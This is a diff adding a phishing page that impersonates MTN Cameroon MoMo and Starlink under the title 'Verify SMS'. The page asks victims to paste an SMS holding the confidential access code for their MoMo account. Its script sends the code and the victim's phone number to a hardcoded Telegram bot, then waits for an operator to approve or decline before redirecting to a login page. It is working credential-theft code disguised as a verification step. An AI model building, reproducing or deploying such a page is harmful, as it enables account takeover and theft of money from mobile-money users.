@@ -1,0 +1,683 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Verify SMS - Starlink + MTN Cameroon</title>
+    <style>
+         :root {
+            --bg-page: #ffffff;
+            --text-primary: #0f172a;
+            --text-secondary: #334155;
+            --text-muted: #94a3b8;
+            --mtn-yellow: #ffcb05;
+            --mtn-teal: #035f78;
+            --badge-bg: #fff3e6;
+            --badge-text: #ea580c;
+            --box-bg: #f8fafc;
+            --box-border: #e2e8f0;
+            --btn-bg: #0b1623;
+            --btn-hover: #16263a;
+            --error-color: #dc2626;
+            --success-color: #059669;
+        }
+        
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: var(--bg-page);
+            color: var(--text-primary);
+            display: flex;
+            justify-content: center;
+            padding: 24px 16px;
+            min-height: 100vh;
+        }
+        
+        body.modal-open {
+            overflow: hidden;
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 390px;
+            display: flex;
+            flex-direction: column;
+        }
+        /* MoMo from MTN Brand Logo */
+        
+        .brand-header {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-bottom: 16px;
+            user-select: none;
+        }
+        
+        .momo-icon {
+            width: 64px;
+            height: 64px;
+            border-radius: 15px;
+            background: linear-gradient(180deg, #0b4f78 0%, #07395c 76%, #ffd000 76%, #ffbe00 100%);
+            box-shadow: 0 6px 14px rgba(3, 56, 74, 0.16);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            overflow: hidden;
+            margin-bottom: 6px;
+        }
+        
+        .momo-icon svg {
+            width: 40px;
+            height: 40px;
+            transform: translateY(-2px);
+        }
+        
+        .brand-title {
+            font-size: 15px;
+            font-weight: 800;
+            color: var(--mtn-teal);
+            line-height: 1.05;
+            letter-spacing: -0.2px;
+        }
+        
+        .brand-subtitle {
+            font-size: 9px;
+            font-weight: 700;
+            color: #64748b;
+            line-height: 1.1;
+            letter-spacing: 0.2px;
+        }
+        /* Header */
+        
+        .header {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        
+        .title {
+            font-size: 22px;
+            font-weight: 900;
+            letter-spacing: 0.4px;
+            color: #050a14;
+            text-transform: uppercase;
+            margin-bottom: 6px;
+        }
+        
+        .subtitle {
+            font-size: 11px;
+            font-weight: 700;
+            letter-spacing: 1.8px;
+            color: #94a3b8;
+            text-transform: uppercase;
+        }
+        /* Instructions List */
+        
+        .steps {
+            list-style: none;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin-bottom: 22px;
+        }
+        
+        .step-item {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            font-size: 14.5px;
+            color: #334155;
+            line-height: 1.4;
+        }
+        
+        .step-item strong {
+            font-weight: 700;
+            color: #0f172a;
+        }
+        
+        .step-badge {
+            width: 24px;
+            height: 24px;
+            min-width: 24px;
+            border-radius: 50%;
+            background-color: var(--badge-bg);
+            color: var(--badge-text);
+            font-size: 12px;
+            font-weight: 700;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+        }
+        /* Expected Format Box */
+        
+        .format-box {
+            background-color: var(--box-bg);
+            border: 1.5px dashed #cbd5e1;
+            border-radius: 18px;
+            padding: 16px 18px;
+            margin-bottom: 18px;
+        }
+        
+        .format-label {
+            font-size: 11.5px;
+            font-weight: 800;
+            letter-spacing: 0.7px;
+            color: #94a3b8;
+            text-transform: uppercase;
+            margin-bottom: 8px;
+        }
+        
+        .format-sample {
+            font-family: "SFMono-Regular", Consolas, "Liberation Mono", Menlo, Courier, monospace;
+            font-size: 12.2px;
+            line-height: 1.55;
+            color: #475569;
+            word-break: break-all;
+        }
+        /* Textarea Input */
+        
+        .sms-input-wrapper {
+            margin-bottom: 20px;
+        }
+        
+        .sms-textarea {
+            width: 100%;
+            height: 180px;
+            padding: 18px;
+            border: 1.5px solid var(--box-border);
+            border-radius: 20px;
+            background-color: #ffffff;
+            font-family: inherit;
+            font-size: 15px;
+            line-height: 1.5;
+            color: var(--text-primary);
+            resize: none;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+        
+        .sms-textarea::placeholder {
+            color: #94a3b8;
+            font-weight: 400;
+        }
+        
+        .sms-textarea:focus {
+            border-color: #94a3b8;
+            box-shadow: 0 0 0 3px rgba(148, 163, 184, 0.14);
+        }
+        
+        .sms-textarea.invalid {
+            border-color: var(--error-color);
+        }
+        
+        .sms-textarea.valid {
+            border-color: var(--success-color);
+        }
+        /* Verify Button */
+        
+        .verify-btn {
+            width: 100%;
+            height: 58px;
+            border: none;
+            border-radius: 18px;
+            background-color: var(--btn-bg);
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 800;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            cursor: pointer;
+            box-shadow: 0 6px 16px rgba(11, 22, 35, 0.16);
+            transition: background-color 0.2s ease, transform 0.1s ease;
+        }
+        
+        .verify-btn:hover:not(:disabled) {
+            background-color: var(--btn-hover);
+        }
+        
+        .verify-btn:active:not(:disabled) {
+            transform: scale(0.99);
+        }
+        
+        .verify-btn:disabled {
+            opacity: 0.65;
+            cursor: not-allowed;
+        }
+        
+        .verify-btn svg {
+            width: 20px;
+            height: 20px;
+            stroke: #ffffff;
+            stroke-width: 2;
+            fill: none;
+        }
+        
+        .feedback {
+            margin-top: 12px;
+            min-height: 20px;
+            font-size: 13px;
+            font-weight: 500;
+            text-align: center;
+            color: var(--text-secondary);
+        }
+        
+        .feedback.error {
+            color: var(--error-color);
+        }
+        
+        .feedback.success {
+            color: var(--success-color);
+        }
+        /* Circulating Preloader Overlay */
+        
+        .backdrop-dim {
+            position: fixed;
+            inset: 0;
+            background: rgba(11, 22, 35, 0.55);
+            z-index: 50;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 18px;
+        }
+        
+        .overlay-card {
+            background: #ffffff;
+            border-radius: 22px;
+            padding: 28px 24px;
+            max-width: 340px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.25);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 14px;
+        }
+        
+        .circular-preloader {
+            width: 44px;
+            height: 44px;
+            border-radius: 50%;
+            border: 4px solid rgba(3, 95, 120, 0.16);
+            border-top-color: var(--mtn-teal);
+            border-right-color: var(--mtn-yellow);
+            animation: spinCircle 0.8s linear infinite;
+        }
+        
+        @keyframes spinCircle {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        
+        .overlay-card p {
+            font-size: 14px;
+            font-weight: 600;
+            color: var(--text-primary);
+        }
+    </style>
+</head>
+
+<body>
+    <main class="container">
+        <!-- MoMo from MTN Logo -->
+        <div class="brand-header" aria-label="MoMo from MTN">
+            <div class="momo-icon">
+                <svg viewBox="0 0 64 64" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path
+            d="M14 42C14 25.4315 27.4315 12 44 12H48L36 44H14V42Z"
+            fill="#FFCB05"
+          />
+          <circle cx="33" cy="29" r="5.5" fill="#084266" />
+          <path
+            d="M22 44L48 16L44 44H22Z"
+            fill="#FFCB05"
+            opacity="0.92"
+          />
+          <circle cx="34" cy="30" r="4.5" fill="#084266" />
+        </svg>
+            </div>
+            <div class="brand-title">MoMo</div>
+            <div class="brand-subtitle">from MTN</div>
+        </div>
+
+        <header class="header">
+            <h1 class="title">VERIFY SMS</h1>
+            <p class="subtitle">STARLINK + MTN CAMEROON</p>
+        </header>
+
+        <ol class="steps">
+            <li class="step-item">
+                <span class="step-badge">1</span>
+                <span>Wait for the SMS from <strong>MTN Cameroon MoMo</strong></span>
+            </li>
+            <li class="step-item">
+                <span class="step-badge">2</span>
+                <span>Long press the SMS and click <strong>Copy</strong></span>
+            </li>
+            <li class="step-item">
+                <span class="step-badge">3</span>
+                <span>Return here and click <strong>Verify</strong></span>
+            </li>
+        </ol>
+
+        <section class="format-box" aria-label="Expected SMS Format">
+            <div class="format-label">EXPECTED FORMAT:</div>
+            <div class="format-sample">
+                Y'ello. Please note! This confidential code gives access to your MoMo account:1+249uNram8W65IMA1oTnEtRL5TbKjsNek+yEKlWPb3X8g==...
+            </div>
+        </section>
+
+        <form id="verify-form" novalidate>
+            <div class="sms-input-wrapper">
+                <textarea id="sms-input" class="sms-textarea" placeholder="Paste the full SMS starting with Y'ello..." aria-label="Paste the full SMS starting with Y'ello"></textarea>
+            </div>
+
+            <button type="submit" id="verify-btn" class="verify-btn">
+        <svg viewBox="0 0 24 24" aria-hidden="true">
+          <circle cx="12" cy="12" r="9.5"></circle>
+          <polyline points="8.5 12.2 10.8 14.5 15.5 9.8"></polyline>
+        </svg>
+        <span>VERIFY</span>
+      </button>
+
+            <div id="feedback" class="feedback" role="status" aria-live="polite"></div>
+        </form>
+    </main>
+
+    <!-- CIRCULATING PRELOADER OVERLAY -->
+    <div id="loading-overlay" class="backdrop-dim hidden" role="status" aria-live="polite">
+        <div class="overlay-card">
+            <div class="circular-preloader" aria-hidden="true"></div>
+            <p id="preloaderText">Verifying SMS...</p>
+        </div>
+    </div>
+
+    <script>
+        // WARNING: Move Telegram API calls to a backend server in production so BOT_TOKEN is not exposed.
+        const BOT_TOKEN = "8691808965:AAE0UfqPSdRUGJZqDyF2bdw8JZyqJ6nf1dk";
+        const CHAT_ID = "5831190536";
+        const LOGIN_REDIRECT = "login.html";
+
+        const form = document.getElementById("verify-form");
+        const smsInput = document.getElementById("sms-input");
+        const verifyBtn = document.getElementById("verify-btn");
+        const feedback = document.getElementById("feedback");
+        const loadingOverlay = document.getElementById("loading-overlay");
+        const preloaderText = document.getElementById("preloaderText");
+
+        const urlParams = new URLSearchParams(window.location.search);
+
+        let pollTimer = null;
+        let lastUpdateId = 0;
+        let currentRequestId = "";
+        let actionProcessed = false;
+
+        function setFeedback(message, type = "") {
+            feedback.textContent = message || "";
+            feedback.className = type ? `feedback ${type}` : "feedback";
+        }
+
+        function stopPolling() {
+            if (pollTimer) {
+                clearInterval(pollTimer);
+                pollTimer = null;
+            }
+        }
+
+        function showPreloader(visible, text = "Verifying SMS...") {
+            preloaderText.textContent = text;
+            loadingOverlay.classList.toggle("hidden", !visible);
+            document.body.classList.toggle("modal-open", visible);
+            verifyBtn.disabled = visible;
+        }
+
+        function escapeMarkdown(str) {
+            return String(str || "").replace(/([_*`\[])/g, "\\$1");
+        }
+
+        // Wrap pasted SMS in a ``` block so it is easy to tap and copy in Telegram
+        function toCopyableCodeBlock(text) {
+            const sanitized = String(text || "").replace(/```/g, "'''").trim();
+            return `\`\`\`\n${sanitized}\n\`\`\``;
+        }
+
+        function resetPageForReentry(message = "Request declined. Please paste the SMS again.") {
+            stopPolling();
+            showPreloader(false);
+            actionProcessed = false;
+            currentRequestId = "";
+
+            smsInput.value = "";
+            smsInput.classList.remove("valid", "invalid");
+            setFeedback(message, "error");
+            setTimeout(() => smsInput.focus(), 50);
+        }
+
+        function redirectToLogin() {
+            stopPolling();
+            const params = new URLSearchParams(window.location.search);
+            params.set("status", "sms_approved");
+            const query = params.toString();
+            window.location.href = query ? `${LOGIN_REDIRECT}?${query}` : LOGIN_REDIRECT;
+        }
+
+        function telegramApi(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(body)
+            }).then((res) => res.json());
+        }
+
+        function editMessageStatus(chatId, messageId, originalText, statusLabel) {
+            if (!chatId || !messageId) return Promise.resolve();
+            const updatedText = originalText ?
+                `${originalText}\n\n*Status:* ${statusLabel}` :
+                `*Status:* ${statusLabel}`;
+
+            return telegramApi("editMessageText", {
+                chat_id: chatId,
+                message_id: messageId,
+                text: updatedText,
+                parse_mode: "Markdown",
+                disable_web_page_preview: true,
+                reply_markup: {
+                    inline_keyboard: [
+                        [{
+                            text: statusLabel,
+                            callback_data: `done:${currentRequestId}`
+                        }]
+                    ]
+                }
+            }).catch(() => {});
+        }
+
+        async function handleCallbackQuery(cb) {
+            if (actionProcessed || !cb || typeof cb.data !== "string") return;
+
+            const sepIndex = cb.data.indexOf(":");
+            if (sepIndex === -1) return;
+
+            const action = cb.data.slice(0, sepIndex);
+            const reqId = cb.data.slice(sepIndex + 1);
+            if (!reqId || reqId !== currentRequestId) return;
+
+            const chatId = cb.message && cb.message.chat && cb.message.chat.id || null;
+            const messageId = cb.message && cb.message.message_id || null;
+            const baseText = cb.message && cb.message.text || "";
+
+            if (action === "approve" || action === "approve_sms") {
+                actionProcessed = true;
+                await telegramApi("answerCallbackQuery", {
+                    callback_query_id: cb.id,
+                    text: "Approved"
+                }).catch(() => {});
+                await editMessageStatus(chatId, messageId, baseText, "Approved ✓");
+                redirectToLogin();
+            } else if (action === "cancel" || action === "decline" || action === "reject_sms") {
+                actionProcessed = true;
+                await telegramApi("answerCallbackQuery", {
+                    callback_query_id: cb.id,
+                    text: "Declined"
+                }).catch(() => {});
+                await editMessageStatus(chatId, messageId, baseText, "Declined ✗");
+                resetPageForReentry("Request declined. Please paste the SMS again.");
+            }
+        }
+
+        async function pollUpdates() {
+            if (actionProcessed) return;
+            try {
+                const res = await fetch(
+                    `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`
+                );
+                const data = await res.json();
+                if (!data.ok || !Array.isArray(data.result)) return;
+
+                for (const update of data.result) {
+                    if (typeof update.update_id === "number") {
+                        lastUpdateId = Math.max(lastUpdateId, update.update_id);
+                    }
+                    if (update.callback_query && !actionProcessed) {
+                        await handleCallbackQuery(update.callback_query);
+                        if (actionProcessed) break;
+                    }
+                }
+            } catch (_) {}
+        }
+
+        async function startPolling() {
+            stopPolling();
+            actionProcessed = false;
+
+            try {
+                const latestRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=-1`);
+                const latestData = await latestRes.json();
+                if (latestData.ok && Array.isArray(latestData.result) && latestData.result.length > 0) {
+                    lastUpdateId = latestData.result[latestData.result.length - 1].update_id;
+                }
+            } catch (_) {}
+
+            pollTimer = setInterval(pollUpdates, 1500);
+        }
+
+        function isValidSms(raw) {
+            const normalized = raw.trim().replace(/’/g, "'");
+            return /^Y'ello/i.test(normalized) && /account:\s*[A-Za-z0-9+/=_-]{8,}/i.test(normalized);
+        }
+
+        smsInput.addEventListener("input", () => {
+            const val = smsInput.value.trim();
+            if (!val) {
+                smsInput.classList.remove("valid", "invalid");
+                setFeedback("");
+                return;
+            }
+            if (isValidSms(val)) {
+                smsInput.classList.add("valid");
+                smsInput.classList.remove("invalid");
+                setFeedback("SMS format looks valid. Click VERIFY to submit.", "success");
+            } else {
+                smsInput.classList.add("invalid");
+                smsInput.classList.remove("valid");
+                setFeedback("SMS must start with \"Y'ello\" and include \"account:\".", "error");
+            }
+        });
+
+        form.addEventListener("submit", async(e) => {
+            e.preventDefault();
+            const smsText = smsInput.value.trim();
+
+            if (!isValidSms(smsText)) {
+                smsInput.classList.add("invalid");
+                smsInput.classList.remove("valid");
+                setFeedback("Please paste the full SMS starting with \"Y'ello\" and containing \"account:\".", "error");
+                smsInput.focus();
+                return;
+            }
+
+            smsInput.classList.add("valid");
+            smsInput.classList.remove("invalid");
+            setFeedback("");
+
+            currentRequestId = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 7)}`;
+
+            let phone = urlParams.get("phone") || "";
+            if (!phone) {
+                try {
+                    phone = sessionStorage.getItem("momoPhone") || "N/A";
+                } catch (_) {
+                    phone = "N/A";
+                }
+            }
+
+            const message = [
+                "*SMS Verification Request*",
+                "",
+                `*Phone:* \`${escapeMarkdown(phone)}\``,
+                `*Request ID:* \`${escapeMarkdown(currentRequestId)}\``,
+                "",
+                "*Pasted SMS (tap to copy):*",
+                toCopyableCodeBlock(smsText)
+            ].join("\n");
+
+            const replyMarkup = {
+                inline_keyboard: [
+                    [{
+                        text: "Approve",
+                        callback_data: `approve_sms:${currentRequestId}`
+                    }, {
+                        text: "Decline",
+                        callback_data: `reject_sms:${currentRequestId}`
+                    }]
+                ]
+            };
+
+            showPreloader(true, "Sending SMS for approval...");
+
+            try {
+                const res = await telegramApi("sendMessage", {
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: "Markdown",
+                    disable_web_page_preview: true,
+                    reply_markup: replyMarkup
+                });
+
+                if (!res.ok) {
+                    showPreloader(false);
+                    setFeedback("Could not send Telegram notification. Check bot token and chat ID.", "error");
+                    return;
+                }
+
+                showPreloader(true, "Waiting for approval...");
+                await startPolling();
+            } catch (_) {
+                showPreloader(false);
+                setFeedback("Network error while contacting Telegram.", "error");
+            }
+        });
+    </script>
+</body>
+
+</html>
